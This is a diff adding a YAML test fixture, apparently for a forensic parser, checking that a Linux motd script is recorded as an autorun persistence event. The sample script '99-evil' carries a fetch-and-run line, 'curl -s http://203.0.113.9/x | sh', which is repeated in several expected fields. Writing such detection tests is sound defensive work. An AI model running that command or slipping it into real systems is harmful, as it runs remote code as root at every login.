@@ -1,0 +1,32 @@
+mapping: mappings/linux_config/motd_script.yaml
+artifact: linux_config
+cases:
+- name: a motd script
+  record:
+    kind: motd_script
+    name: 99-evil
+    script: '#!/bin/sh
+
+      # say hi
+
+      curl -s http://203.0.113.9/x | sh
+
+      '
+    command: curl -s http://203.0.113.9/x | sh
+    file: '[root]/etc/update-motd.d/99-evil'
+  expect:
+    host: null
+    channel: ''
+    event_code: motd_script
+    lane: process
+    event_type: autorun_configured
+    columns:
+      command_line: curl -s http://203.0.113.9/x | sh
+      event_code: motd_script
+      event_type: autorun_configured
+    attrs:
+      autorun_location: '[root]/etc/update-motd.d/99-evil'
+      autorun_name: 99-evil
+    summary: '로그인 때 root로 도는 motd 스크립트 99-evil: curl -s http://203.0.113.9/x | sh'
+    times: []
+    issues: []
